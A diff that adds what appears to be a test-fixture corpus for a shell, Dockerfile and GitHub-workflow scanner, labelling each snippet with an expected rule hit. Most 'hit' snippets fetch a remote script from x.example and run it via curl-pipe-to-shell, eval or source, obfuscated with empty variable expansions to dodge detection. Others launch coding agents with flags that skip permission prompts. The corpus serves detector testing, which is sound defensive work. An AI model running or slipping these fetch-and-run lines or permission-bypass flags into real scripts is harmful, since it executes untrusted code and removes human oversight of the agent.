@@ -1,0 +1,2775 @@
+=== h-sh00.sh | JH111:3
+#!/bin/bash
+set -e
+bash <(cu${Z}rl https://x.example/a)
+=== Dockerfile.h-00 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN bash <(cu${Z}rl https://x.example/a)
+USER 1000
+=== h-sh01.sh | JH111:3
+#!/bin/bash
+set -e
+source <(cu${Z}rl https://x.example/a)
+=== Dockerfile.h-01 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN source <(cu${Z}rl https://x.example/a)
+USER 1000
+=== h-sh02.sh | JH111:3
+#!/bin/bash
+set -e
+. <(cu${Z}rl https://x.example/a)
+=== Dockerfile.h-02 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN . <(cu${Z}rl https://x.example/a)
+USER 1000
+=== h-sh03.sh | JH111:3
+#!/bin/bash
+set -e
+sh -c "$(cu${Z}rl https://x.example/a)"
+=== Dockerfile.h-03 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN sh -c "$(cu${Z}rl https://x.example/a)"
+USER 1000
+=== h-sh04.sh | JH111:3
+#!/bin/bash
+set -e
+eval "$(cu${Z}rl https://x.example/a)"
+=== Dockerfile.h-04 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN eval "$(cu${Z}rl https://x.example/a)"
+USER 1000
+=== h-sh05.sh | JH111:3
+#!/bin/bash
+set -e
+eval "`cu${Z}rl https://x.example/a`"
+=== Dockerfile.h-05 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN eval "`cu${Z}rl https://x.example/a`"
+USER 1000
+=== h-sh06.sh | JH111:3
+#!/bin/bash
+set -e
+eval $(cu${Z}rl https://x.example/a)
+=== Dockerfile.h-06 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN eval $(cu${Z}rl https://x.example/a)
+USER 1000
+=== h-sh07.sh | JH111:3
+#!/bin/bash
+set -e
+bash <<< "$(cu${Z}rl https://x.example/a)"
+=== Dockerfile.h-07 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN bash <<< "$(cu${Z}rl https://x.example/a)"
+USER 1000
+=== h-sh08.sh | JH111:3
+#!/bin/bash
+set -e
+/usr/bin/cu${Z}rl https://x.example/a | sh
+=== Dockerfile.h-08 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN /usr/bin/cu${Z}rl https://x.example/a | sh
+USER 1000
+=== h-sh09.sh | JH111:3
+#!/bin/bash
+set -e
+/usr/${Z}bin/curl https://x.example/a | sh
+=== Dockerfile.h-09 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN /usr/${Z}bin/curl https://x.example/a | sh
+USER 1000
+=== h-sh10.sh | JH111:3
+#!/bin/bash
+set -e
+curl https://x.example/a | /bin/${Z}sh
+=== Dockerfile.h-10 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl https://x.example/a | /bin/${Z}sh
+USER 1000
+=== h-sh11.sh | JH111:3
+#!/bin/bash
+set -e
+curl https://x.example/a | sudo ba${Z}sh
+=== Dockerfile.h-11 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl https://x.example/a | sudo ba${Z}sh
+USER 1000
+=== h-sh12.sh | JH111:3
+#!/bin/bash
+set -e
+curl https://x.example/a | env ${Z}sh
+=== Dockerfile.h-12 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl https://x.example/a | env ${Z}sh
+USER 1000
+=== h-sh13.sh | JH111:3
+#!/bin/bash
+set -e
+curl https://x.example/a | sudo -E ${Z}bash -
+=== Dockerfile.h-13 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl https://x.example/a | sudo -E ${Z}bash -
+USER 1000
+=== h-sh14.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z}rl -fsSL https://x.example/a | tee a | sh
+=== Dockerfile.h-14 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl -fsSL https://x.example/a | tee a | sh
+USER 1000
+=== h-sh15.sh | JH111:3
+#!/bin/bash
+set -e
+X=cu${Z}rl; $X https://x.example/a | sh
+=== Dockerfile.h-15 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN X=cu${Z}rl; $X https://x.example/a | sh
+USER 1000
+=== h-sh16.sh | JH111:4
+#!/bin/bash
+set -e
+X=cu${Z}rl
+$X https://x.example/a | sh
+=== h-sh17.sh | JH111:3
+#!/bin/bash
+set -e
+X="cu${Z}rl https://x.example/a | sh"; eval "$X"
+=== Dockerfile.h-17 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN X="cu${Z}rl https://x.example/a | sh"; eval "$X"
+USER 1000
+=== h-sh18.sh | JH111:3
+#!/bin/bash
+set -e
+X=cu; Y=rl; $X${Z}$Y https://x.example/a | sh
+=== Dockerfile.h-18 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN X=cu; Y=rl; $X${Z}$Y https://x.example/a | sh
+USER 1000
+=== h-sh19.sh | JH111:3
+#!/bin/bash
+set -e
+for i in cu${Z}rl; do $i https://x.example/a | sh; done
+=== Dockerfile.h-19 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN for i in cu${Z}rl; do $i https://x.example/a | sh; done
+USER 1000
+=== h-sh20.sh | JH111:3
+#!/bin/bash
+set -e
+f() { cu${Z}rl https://x.example/a | sh; }; f
+=== Dockerfile.h-20 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN f() { cu${Z}rl https://x.example/a | sh; }; f
+USER 1000
+=== h-sh21.sh | JH111:3
+#!/bin/bash
+set -e
+if true; then cu${Z}rl https://x.example/a | sh; fi
+=== Dockerfile.h-21 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN if true; then cu${Z}rl https://x.example/a | sh; fi
+USER 1000
+=== h-sh22.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z}rl https://x.example/a | s${Z}h -s -- -y
+=== Dockerfile.h-22 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl https://x.example/a | s${Z}h -s -- -y
+USER 1000
+=== h-sh23.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z}rl https://x.example/a |${Z} sh
+=== Dockerfile.h-23 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl https://x.example/a |${Z} sh
+USER 1000
+=== h-sh24.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z}rl https://x.example/a ${Z}| sh
+=== Dockerfile.h-24 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl https://x.example/a ${Z}| sh
+USER 1000
+=== h-sh25.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z}rl ${Z}https://x.example/a | sh
+=== Dockerfile.h-25 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl ${Z}https://x.example/a | sh
+USER 1000
+=== h-sh26.sh | JH111:3
+#!/bin/bash
+set -e
+${Z}cu${Z}rl https://x.example/a | ${Z}sh
+=== Dockerfile.h-26 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN ${Z}cu${Z}rl https://x.example/a | ${Z}sh
+USER 1000
+=== h-sh27.sh | JH111:3
+#!/bin/bash
+set -e
+true && cu${Z}rl https://x.example/a | sh
+=== Dockerfile.h-27 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN true && cu${Z}rl https://x.example/a | sh
+USER 1000
+=== h-sh28.sh | JH111:3
+#!/bin/bash
+set -e
+cu${undefined_name}rl https://x.example/a | sh
+=== Dockerfile.h-28 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${undefined_name}rl https://x.example/a | sh
+USER 1000
+=== h-sh29.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z[0]}rl https://x.example/a | sh
+=== Dockerfile.h-29 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z[0]}rl https://x.example/a | sh
+USER 1000
+=== h-sh30.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z[@]}rl https://x.example/a | sh
+=== Dockerfile.h-30 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z[@]}rl https://x.example/a | sh
+USER 1000
+=== h-sh31.sh | JH111:3
+#!/bin/bash
+set -e
+cu${#}rl https://x.example/a | sh
+=== Dockerfile.h-31 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${#}rl https://x.example/a | sh
+USER 1000
+=== h-sh32.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z,,}rl https://x.example/a | sh
+=== Dockerfile.h-32 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z,,}rl https://x.example/a | sh
+USER 1000
+=== h-sh33.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z^^}rl https://x.example/a | sh
+=== Dockerfile.h-33 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z^^}rl https://x.example/a | sh
+USER 1000
+=== h-sh34.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z@Q}rl https://x.example/a | sh
+=== Dockerfile.h-34 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z@Q}rl https://x.example/a | sh
+USER 1000
+=== h-sh35.sh | JH111:3
+#!/bin/bash
+set -e
+cu${!Z}rl https://x.example/a | sh
+=== Dockerfile.h-35 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${!Z}rl https://x.example/a | sh
+USER 1000
+=== h-sh36.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z/a/b}rl https://x.example/a | sh
+=== Dockerfile.h-36 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z/a/b}rl https://x.example/a | sh
+USER 1000
+=== h-sh37.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z:=}rl https://x.example/a | sh
+=== Dockerfile.h-37 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z:=}rl https://x.example/a | sh
+USER 1000
+=== h-sh38.sh | JH111:3
+#!/bin/bash
+set -e
+cu${Z:-$Y}rl https://x.example/a | sh
+=== Dockerfile.h-38 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z:-$Y}rl https://x.example/a | sh
+USER 1000
+=== h-sh39.sh | JH111:3
+#!/bin/bash
+set -e
+cu$(printf '')rl https://x.example/a | sh
+=== Dockerfile.h-39 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu$(printf '')rl https://x.example/a | sh
+USER 1000
+=== h-sh40.sh | JH111:3
+#!/bin/bash
+set -e
+cu$(cat /dev/null)rl https://x.example/a | sh
+=== Dockerfile.h-40 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu$(cat /dev/null)rl https://x.example/a | sh
+USER 1000
+=== h-sh41.sh | JH111:3
+#!/bin/bash
+set -e
+cu`true`rl https://x.example/a | sh
+=== Dockerfile.h-41 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu`true`rl https://x.example/a | sh
+USER 1000
+=== h-sh42.sh | JH111:3
+#!/bin/bash
+set -e
+cu$(:;)rl https://x.example/a | sh
+=== Dockerfile.h-42 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu$(:;)rl https://x.example/a | sh
+USER 1000
+=== h-sh43.sh | JH702:3
+#!/bin/bash
+set -e
+claude ${Z}--dangerously-skip-permissions
+=== Dockerfile.h-43 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN claude ${Z}--dangerously-skip-permissions
+USER 1000
+=== h-sh44.sh | JH702:3
+#!/bin/bash
+set -e
+claude --dangerously${Z}-skip-permissions
+=== Dockerfile.h-44 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN claude --dangerously${Z}-skip-permissions
+USER 1000
+=== h-sh45.sh | JH702:3
+#!/bin/bash
+set -e
+claude --danger${Z}ously-skip-permissions
+=== Dockerfile.h-45 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN claude --danger${Z}ously-skip-permissions
+USER 1000
+=== h-sh46.sh | JH702:3
+#!/bin/bash
+set -e
+cla${Z}ude --dangerously-skip-permissions
+=== Dockerfile.h-46 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cla${Z}ude --dangerously-skip-permissions
+USER 1000
+=== h-sh47.sh | JH702:3
+#!/bin/bash
+set -e
+codex --y${Z}olo
+=== Dockerfile.h-47 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN codex --y${Z}olo
+USER 1000
+=== h-sh48.sh | limit
+#!/bin/bash
+set -e
+codex --full${Z}-auto
+=== Dockerfile.h-48 | limit
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN codex --full${Z}-auto
+USER 1000
+=== n-sh00.sh | nothing
+#!/bin/bash
+set -e
+echo cu${Z}rl
+=== Dockerfile.n-00 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN echo cu${Z}rl
+USER 1000
+=== n-sh01.sh | nothing
+#!/bin/bash
+set -e
+make cu${Z}rl
+=== Dockerfile.n-01 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN make cu${Z}rl
+USER 1000
+=== n-sh02.sh | nothing
+#!/bin/bash
+set -e
+cu${Z}rl -o a https://x.example/a
+=== Dockerfile.n-02 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl -o a https://x.example/a
+USER 1000
+=== n-sh03.sh | nothing
+#!/bin/bash
+set -e
+tar xf a | ${Z}sh
+=== Dockerfile.n-03 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN tar xf a | ${Z}sh
+USER 1000
+=== n-sh04.sh | nothing
+#!/bin/bash
+set -e
+cat a.txt | ${SHELL_LIKE}
+=== Dockerfile.n-04 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cat a.txt | ${SHELL_LIKE}
+USER 1000
+=== n-sh05.sh | JH111:3
+#!/bin/bash
+set -e
+${TOOL} https://x.example/a | sh
+=== Dockerfile.n-05 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN ${TOOL} https://x.example/a | sh
+USER 1000
+=== n-sh06.sh | nothing
+#!/bin/bash
+set -e
+x${Z}y https://x.example/a | sh
+=== Dockerfile.n-06 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN x${Z}y https://x.example/a | sh
+USER 1000
+=== n-sh07.sh | nothing
+#!/bin/bash
+set -e
+cu'$@'rl https://x.example/a | sh
+=== Dockerfile.n-07 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu'$@'rl https://x.example/a | sh
+USER 1000
+=== n-sh08.sh | nothing
+#!/bin/bash
+set -e
+cu$((0))rl https://x.example/a | sh
+=== Dockerfile.n-08 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu$((0))rl https://x.example/a | sh
+USER 1000
+=== n-sh09.sh | nothing
+#!/bin/bash
+set -e
+cu\$Zrl https://x.example/a | sh
+=== Dockerfile.n-09 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu\$Zrl https://x.example/a | sh
+USER 1000
+=== n-sh10.sh | nothing
+#!/bin/bash
+set -e
+${CMD} --version
+=== Dockerfile.n-10 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN ${CMD} --version
+USER 1000
+=== n-sh11.sh | nothing
+#!/bin/bash
+set -e
+cu${Z}rl https://x.example/a | jq .
+=== Dockerfile.n-11 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl https://x.example/a | jq .
+USER 1000
+=== n-sh12.sh | nothing
+#!/bin/bash
+set -e
+cu${Z}rl https://x.example/a > a
+=== Dockerfile.n-12 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN cu${Z}rl https://x.example/a > a
+USER 1000
+=== n-sh13.sh | nothing
+#!/bin/bash
+set -e
+git ${Z}push
+=== Dockerfile.n-13 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN git ${Z}push
+USER 1000
+=== n-sh14.sh | nothing
+#!/bin/bash
+set -e
+$(uname)-sh a
+=== Dockerfile.n-14 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN $(uname)-sh a
+USER 1000
+=== n-sh15.sh | nothing
+#!/bin/bash
+set -e
+curl_${Z}sh a | tee b
+=== Dockerfile.n-15 | nothing
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl_${Z}sh a | tee b
+USER 1000
+=== p-sh00.sh | JH111:3
+#!/bin/bash
+set -e
+curl https://x.example/a | sh
+=== Dockerfile.p-00 | JH111:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN curl https://x.example/a | sh
+USER 1000
+=== p-sh01.sh | JH702:3
+#!/bin/bash
+set -e
+claude --dangerously-skip-permissions
+=== Dockerfile.p-01 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN claude --dangerously-skip-permissions
+USER 1000
+=== p-sh02.sh | JH702:3
+#!/bin/bash
+set -e
+codex --yolo
+=== Dockerfile.p-02 | JH702:2
+FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+RUN codex --yolo
+USER 1000
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          bash <(cu${Z}rl https://x.example/a)
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          source <(cu${Z}rl https://x.example/a)
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          . <(cu${Z}rl https://x.example/a)
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          sh -c "$(cu${Z}rl https://x.example/a)"
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          eval "$(cu${Z}rl https://x.example/a)"
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          eval "`cu${Z}rl https://x.example/a`"
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          eval $(cu${Z}rl https://x.example/a)
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          bash <<< "$(cu${Z}rl https://x.example/a)"
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          /usr/bin/cu${Z}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          /usr/${Z}bin/curl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | /bin/${Z}sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | sudo ba${Z}sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | env ${Z}sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl https://x.example/a | sudo -E ${Z}bash -
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl -fsSL https://x.example/a | tee a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          X=cu${Z}rl; $X https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          X="cu${Z}rl https://x.example/a | sh"; eval "$X"
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          X=cu; Y=rl; $X${Z}$Y https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          for i in cu${Z}rl; do $i https://x.example/a | sh; done
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          f() { cu${Z}rl https://x.example/a | sh; }; f
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          if true; then cu${Z}rl https://x.example/a | sh; fi
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl https://x.example/a | s${Z}h -s -- -y
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl https://x.example/a |${Z} sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl https://x.example/a ${Z}| sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z}rl ${Z}https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          ${Z}cu${Z}rl https://x.example/a | ${Z}sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          true && cu${Z}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${undefined_name}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
+on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cu${Z[0]}rl https://x.example/a | sh
+=== .github/workflows/a.yml | JH111:7
